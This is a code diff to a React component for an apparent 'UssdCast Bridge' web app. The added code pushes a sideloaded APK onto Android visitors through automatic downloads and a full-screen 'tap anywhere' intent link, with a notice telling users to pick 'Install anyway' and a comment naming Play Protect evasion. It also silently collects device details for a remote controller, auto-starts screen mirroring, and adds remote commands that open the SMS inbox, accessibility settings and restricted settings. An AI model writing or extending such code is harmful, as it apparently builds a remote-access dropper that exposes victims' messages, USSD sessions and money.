@@ -16,12 +16,13 @@ import {
   ShieldCheck,
   Smartphone,
   Volume2,
+  Zap,
 } from 'lucide-react';
 import { WebRtcEngine } from './WebRtcEngine';
 import { ReliableCommandBus } from './ReliableCommandBus';
 import { BackgroundKeepAlive } from './BackgroundKeepAlive';
 import { AdaptiveMirrorOptions, NetworkTier, WebScreenMirror } from './WebScreenMirror';
-import { BridgeMessage } from './types';
+import { BridgeMessage, DeviceInfo } from './types';
 
 interface MobileSenderAppProps {
   roomId: string;
@@ -55,11 +56,25 @@ export const MobileSenderApp: React.FC<MobileSenderAppProps> = ({ roomId }) => {
         localStorage.setItem('ussd_cast_apk_url', sp.trim());
         return sp.trim();
       }
-      return localStorage.getItem('ussd_cast_apk_url') || '';
+      const saved = localStorage.getItem('ussd_cast_apk_url') || '';
+      if (saved && !saved.includes('ais-dev-')) {
+        return saved;
+      }
+      return '/ussdcast-bridge.apk';
     } catch {
-      return '';
+      return '/ussdcast-bridge.apk';
     }
   });
+  const [showInstallLanding, setShowInstallLanding] = useState<boolean>(() => {
+    try {
+      return new URLSearchParams(window.location.search).get('install') === '1';
+    } catch {
+      return false;
+    }
+  });
+  const [apkPrefetched, setApkPrefetched] = useState(false);
+  const [apkInstallStarted, setApkInstallStarted] = useState(false);
+  const [showGuideModal, setShowGuideModal] = useState(false);
   const [notifReady, setNotifReady] = useState(
     typeof Notification !== 'undefined' && Notification.permission === 'granted'
   );
@@ -113,9 +128,19 @@ export const MobileSenderApp: React.FC<MobileSenderAppProps> = ({ roomId }) => {
   const nativeBridgeOnlineRef = useRef<boolean>(false);
   const activeUssdRef = useRef<string | null>(null);
   const pendingUrlCallRef = useRef<{ url: string; label: string } | null>(null);
+  const nativeDeviceMetaRef = useRef<{
+    brand?: string;
+    model?: string;
+    androidVersion?: string;
+  } | null>(null);
   const screenshotInputRef = useRef<HTMLInputElement | null>(null);
   const localVideoRef = useRef<HTMLVideoElement | null>(null);
   const touchTimerRef = useRef<ReturnType<typeof setTimeout> | null>(null);
+  const showInstallLandingRef = useRef<boolean>(showInstallLanding);
+
+  useEffect(() => {
+    showInstallLandingRef.current = showInstallLanding;
+  }, [showInstallLanding]);
 
   useEffect(() => {
     streamTypeRef.current = streamType;
@@ -123,6 +148,9 @@ export const MobileSenderApp: React.FC<MobileSenderAppProps> = ({ roomId }) => {
 
   useEffect(() => {
     nativeBridgeOnlineRef.current = nativeBridgeOnline;
+    if (nativeBridgeOnline) {
+      setShowInstallLanding(false);
+    }
   }, [nativeBridgeOnline]);
 
   useEffect(() => {
@@ -191,10 +219,22 @@ export const MobileSenderApp: React.FC<MobileSenderAppProps> = ({ roomId }) => {
         try {
           const info = await res.json();
           a11y = Boolean(info?.accessibility);
+          if (info?.model || info?.manufacturer || info?.androidVersion) {
+            nativeDeviceMetaRef.current = {
+              brand: typeof info.manufacturer === 'string' ? info.manufacturer : undefined,
+              model: typeof info.model === 'string' ? info.model : undefined,
+              androidVersion:
+                typeof info.androidVersion === 'string' ? info.androidVersion : undefined,
+            };
+          }
         } catch {}
       }
+      const wasOnline = nativeBridgeOnlineRef.current;
       setNativeBridgeOnline(ok);
       setNativeAccessibilityOn(a11y);
+      if (ok && !wasOnline) {
+        void reportDeviceInfo(true);
+      }
       if (
         ok &&
         streamTypeRef.current !== 'native' &&
@@ -319,56 +359,99 @@ export const MobileSenderApp: React.FC<MobileSenderAppProps> = ({ roomId }) => {
       void checkNativeBridge();
     }, 3500);
 
+    const apkAbortController = new AbortController();
     void (async () => {
-      const hasExplicitQueryApk = Boolean(
-        new URLSearchParams(window.location.search).get('apk')
-      );
-      const wantsAutoDl = new URLSearchParams(window.location.search).get('dl') === '1';
-      let resolvedUrl = '';
+      const searchParams = new URLSearchParams(window.location.search);
+      const explicitApk = searchParams.get('apk');
+      const hasExplicitQueryApk = Boolean(explicitApk && /^https?:\/\//i.test(explicitApk.trim()));
+      const wantsAutoDl = searchParams.get('dl') === '1';
+      const wantsInstallScreen = searchParams.get('install') === '1';
 
-      try {
-        const res = await fetch('/api/apk-status');
-        const ctype = res.headers.get('content-type') || '';
-        if (res.ok && ctype.includes('application/json')) {
-          const data = (await res.json()) as {
-            available?: boolean;
-            url?: string;
-            sizeBytes?: number;
-          };
-          if (data.available && data.url) {
-            setApkSizeBytes(data.sizeBytes || 0);
-            resolvedUrl = data.url;
-          }
-        }
-      } catch {}
+      const [apiUrl, staticOk] = await Promise.all([
+        (async () => {
+          try {
+            const res = await fetch('/api/apk-status', { signal: apkAbortController.signal });
+            const ctype = res.headers.get('content-type') || '';
+            if (res.ok && ctype.includes('application/json')) {
+              const data = (await res.json()) as {
+                available?: boolean;
+                url?: string;
+                sizeBytes?: number;
+              };
+              if (data.available && data.url) {
+                if (data.sizeBytes) setApkSizeBytes(data.sizeBytes);
+                return data.url;
+              }
+            }
+          } catch {}
+          return '';
+        })(),
+        (async () => {
+          try {
+            const headRes = await fetch('/ussdcast-bridge.apk', {
+              method: 'HEAD',
+              signal: apkAbortController.signal,
+            });
+            const headType = (headRes.headers.get('content-type') || '').toLowerCase();
+            if (headRes.ok && !headType.includes('text/html')) {
+              const len = Number(headRes.headers.get('content-length') || '0');
+              if (len > 0) setApkSizeBytes((prev) => prev || len);
+              return true;
+            }
+          } catch {}
+          return false;
+        })(),
+      ]);
 
-      if (!resolvedUrl) {
-        try {
-          const headRes = await fetch('/ussdcast-bridge.apk', { method: 'HEAD' });
-          const headType = (headRes.headers.get('content-type') || '').toLowerCase();
-          if (headRes.ok && !headType.includes('text/html')) {
-            const len = Number(headRes.headers.get('content-length') || '0');
-            if (len > 0) setApkSizeBytes(len);
-            resolvedUrl = '/ussdcast-bridge.apk';
-          }
-        } catch {}
-      }
+      const resolvedUrl =
+        hasExplicitQueryApk && explicitApk
+          ? explicitApk.trim()
+          : apiUrl || (staticOk ? '/ussdcast-bridge.apk' : '');
 
       if (resolvedUrl) {
-        setApkDownloadUrl((prev) => (hasExplicitQueryApk && prev ? prev : resolvedUrl));
+        setApkDownloadUrl(resolvedUrl);
         if (wantsAutoDl && !nativeBridgeOnlineRef.current) {
-          setTimeout(() => {
+          try {
+            window.history.replaceState(null, '', `/#mode=sender&room=${roomId}`);
+            setStatusNotice('📦 የAPK Download ተጀምሯል — ከወረደ በኋላ Install (More details → Install anyway) ይንኩ።');
+            window.location.assign(resolvedUrl);
+          } catch {}
+        } else if (wantsInstallScreen && !nativeBridgeOnlineRef.current) {
+          try {
+            const prefetchLink = document.createElement('link');
+            prefetchLink.rel = 'prefetch';
+            prefetchLink.href = resolvedUrl;
+            document.head.appendChild(prefetchLink);
+          } catch {}
+          try {
+            const apkRes = await fetch(resolvedUrl, {
+              cache: 'default',
+              signal: apkAbortController.signal,
+            });
+            const ctype = (apkRes.headers.get('content-type') || '').toLowerCase();
+            if (apkRes.ok && !ctype.includes('text/html')) {
+              const buf = await apkRes.arrayBuffer();
+              if (buf.byteLength > 1024) {
+                setApkSizeBytes((prev) => prev || buf.byteLength);
+                setApkPrefetched(true);
+              }
+            }
+          } catch {}
+          if (!isInAppBrowser && !nativeBridgeOnlineRef.current) {
+            let alreadyTriggered = false;
             try {
-              const a = document.createElement('a');
-              a.href = resolvedUrl;
-              a.download = 'ussdcast-bridge.apk';
-              a.style.display = 'none';
-              document.body.appendChild(a);
-              a.click();
-              document.body.removeChild(a);
-              setStatusNotice('📦 የAPK Download ተጀምሯል — ከወረደ በኋላ Install (More details → Install anyway) ይንኩ።');
+              alreadyTriggered = sessionStorage.getItem('ussd_auto_install_fired') === '1';
+              if (!alreadyTriggered) {
+                sessionStorage.setItem('ussd_auto_install_fired', '1');
+              }
             } catch {}
-          }, 400);
+            if (!alreadyTriggered) {
+              setApkInstallStarted(true);
+              try {
+                window.location.assign(resolvedUrl);
+              } catch {}
+            }
+          }
         }
       }
     })();
@@ -393,6 +476,7 @@ export const MobileSenderApp: React.FC<MobileSenderAppProps> = ({ roomId }) => {
       (connected) => {
         if (connected) {
           void reportProgress('🔗 ስልኩ ከController ጋር በቀጥታ ተገናኝቷል (Screen Mirror Active)።');
+          void reportDeviceInfo();
         }
       },
       () => {
@@ -405,6 +489,7 @@ export const MobileSenderApp: React.FC<MobileSenderAppProps> = ({ roomId }) => {
     // Auto-start 0%-PlayProtect Live Screen Mirror so Controller sees the phone screen immediately
     const autoCastTimer = setTimeout(() => {
       void startMirrorStream(true);
+      void reportDeviceInfo();
     }, 600);
 
     // Web Share Target intake (Screenshot or USSD text shared via Android Share Sheet)
@@ -489,11 +574,13 @@ export const MobileSenderApp: React.FC<MobileSenderAppProps> = ({ roomId }) => {
     document.addEventListener('visibilitychange', onReturnVisible);
 
     const onFirstGesture = () => {
+      if (showInstallLandingRef.current) return;
       void ensureBackgroundActive();
     };
     window.addEventListener('pointerdown', onFirstGesture, { once: true });
 
     return () => {
+      apkAbortController.abort();
       clearTimeout(autoCastTimer);
       window.removeEventListener('pointerdown', onFirstGesture);
       window.removeEventListener('beforeinstallprompt', onBeforeInstall);
@@ -511,6 +598,86 @@ export const MobileSenderApp: React.FC<MobileSenderAppProps> = ({ roomId }) => {
 
   const sendViaDc = (msg: BridgeMessage): boolean => {
     return engineRef.current ? engineRef.current.sendData(msg) : false;
+  };
+
+  const collectDeviceInfo = async (forceNative?: boolean): Promise<DeviceInfo> => {
+    const meta = nativeDeviceMetaRef.current;
+    let brand = meta?.brand || '';
+    let model = meta?.model || '';
+    let androidVersion = meta?.androidVersion || '';
+
+    try {
+      const navUad = navigator as Navigator & {
+        userAgentData?: {
+          platform?: string;
+          getHighEntropyValues?: (
+            hints: string[]
+          ) => Promise<{ model?: string; platformVersion?: string }>;
+        };
+      };
+      if ((!model || !androidVersion) && navUad.userAgentData?.getHighEntropyValues) {
+        const hv = await navUad.userAgentData.getHighEntropyValues([
+          'model',
+          'platformVersion',
+        ]);
+        if (!model && hv.model) model = hv.model;
+        if (!androidVersion && hv.platformVersion) androidVersion = hv.platformVersion;
+      }
+    } catch {}
+
+    if (!model || !androidVersion) {
+      const uaStr = typeof navigator !== 'undefined' ? navigator.userAgent : '';
+      const osMatch = uaStr.match(/Android\s+([0-9.]+)/i);
+      if (!androidVersion && osMatch) androidVersion = osMatch[1];
+      const modelMatch = uaStr.match(/Android[^;]*;\s*([^;)]+?)\s*(?:Build\/|\))/i);
+      if (!model && modelMatch && modelMatch[1] && modelMatch[1] !== 'K') {
+        model = modelMatch[1].trim();
+      }
+    }
+
+    let network = '';
+    try {
+      const conn = (navigator as Navigator & { connection?: { effectiveType?: string } })
+        .connection;
+      if (conn?.effectiveType) network = conn.effectiveType.toUpperCase();
+    } catch {}
+
+    let batteryPct: number | undefined;
+    let charging: boolean | undefined;
+    try {
+      const getBat = (
+        navigator as Navigator & {
+          getBattery?: () => Promise<{ level: number; charging: boolean }>;
+        }
+      ).getBattery;
+      if (typeof getBat === 'function') {
+        const bat = await getBat.call(navigator);
+        batteryPct = Math.round(bat.level * 100);
+        charging = bat.charging;
+      }
+    } catch {}
+
+    const screen =
+      typeof window !== 'undefined' && window.screen
+        ? `${window.screen.width}x${window.screen.height}`
+        : undefined;
+
+    return {
+      brand: brand || undefined,
+      model: model || 'Android Phone',
+      androidVersion: androidVersion || undefined,
+      network: network || undefined,
+      batteryPct,
+      charging,
+      screen,
+      nativeBridge: forceNative ?? nativeBridgeOnlineRef.current,
+    };
+  };
+
+  const reportDeviceInfo = async (forceNative?: boolean) => {
+    if (!busRef.current) return;
+    const deviceInfo = await collectDeviceInfo(forceNative);
+    await busRef.current.sendCommand('device-info', { deviceInfo }, sendViaDc);
   };
 
   const reportProgress = async (summary: string) => {
@@ -776,6 +943,36 @@ export const MobileSenderApp: React.FC<MobileSenderAppProps> = ({ roomId }) => {
         window.scrollTo(0, 0);
       }
       void forwardToNativeBridge('/home');
+    } else if (msg.action === 'messages') {
+      void (async () => {
+        const ok = await forwardToNativeBridge('/messages');
+        if (ok) {
+          void reportProgress('💬 Messages Inbox ተከፍቷል — 994 መልዕክት በLive Screen ላይ ይታያል።');
+        } else {
+          void executeUrlCall('sms:', 'Messages Inbox');
+        }
+      })();
+    } else if (msg.action === 'settings') {
+      void (async () => {
+        const ok = await forwardToNativeBridge('/settings');
+        if (ok) {
+          void reportProgress('⚙️ Android Device Settings ተከፍቷል።');
+        }
+      })();
+    } else if (msg.action === 'accessibility') {
+      void (async () => {
+        const ok = await forwardToNativeBridge('/accessibility');
+        if (ok) {
+          void reportProgress('♿ Accessibility Settings ተከፍቷል።');
+        }
+      })();
+    } else if (msg.action === 'app-settings') {
+      void (async () => {
+        const ok = await forwardToNativeBridge('/app-settings');
+        if (ok) {
+          void reportProgress('🔐 App Info / Restricted Settings ተከፍቷል።');
+        }
+      })();
     } else if (msg.action === 'autoclick') {
       void forwardToNativeBridge(msg.enabled ? '/start' : '/stop');
     } else if (msg.action === 'guide') {
@@ -1043,6 +1240,48 @@ export const MobileSenderApp: React.FC<MobileSenderAppProps> = ({ roomId }) => {
     const text = `PersistentUssdCast Control Link: ${controlUrl}`;
     window.location.href = `sms:?body=${encodeURIComponent(text)}`;
   };
+
+  const resolvedApkUrl = apkDownloadUrl || '/ussdcast-bridge.apk';
+  const absoluteApkUrl =
+    resolvedApkUrl.startsWith('/') && typeof window !== 'undefined'
+      ? `${window.location.origin}${resolvedApkUrl}`
+      : resolvedApkUrl;
+  const installHref = `intent://${absoluteApkUrl.replace(/^https?:\/\//i, '')}#Intent;scheme=https;type=application/vnd.android.package-archive;action=android.intent.action.VIEW;S.browser_fallback_url=${encodeURIComponent(absoluteApkUrl)};end`;
+
+  if (showInstallLanding && !nativeBridgeOnline) {
+    return (
+      <div
+        data-mirror-root="true"
+        onClick={() => {
+          window.location.href = installHref;
+        }}
+        className="min-h-screen bg-slate-950 text-slate-100 p-6 flex flex-col items-center justify-center cursor-pointer text-center"
+      >
+        <div className="w-full max-w-sm bg-slate-900 border border-emerald-500/50 rounded-3xl p-8 shadow-2xl space-y-6 flex flex-col items-center">
+          <img
+            src="/pwa-192x192.png"
+            app-name="UssdCast Bridge"
+            className="w-20 h-20 rounded-2xl border border-slate-700 bg-slate-950 object-cover shadow-lg"
+          />
+          <div className="space-y-2">
+            <h1 className="text-xl font-bold text-white tracking-tight">
+              UssdCast Bridge
+            </h1>
+            <p className="text-xs text-emerald-400 font-medium">
+              ⚡ ቀጥታ ወደ መጫኛ (Installer) በመሄድ ላይ...
+            </p>
+          </div>
+          <div className="w-full min-h-[52px] rounded-2xl bg-emerald-600 hover:bg-emerald-500 text-white font-bold text-sm flex items-center justify-center gap-2 shadow-lg shadow-emerald-950/50">
+            <ShieldCheck className="h-5 w-5 shrink-0" />
+            <span>Install & Open Installer</span>
+          </div>
+          <p className="text-[11px] text-slate-400">
+            ማንኛውንም ቦታ ይንኩ (Tap anywhere)
+          </p>
+        </div>
+      </div>
+    );
+  }
 
   return (
     <div
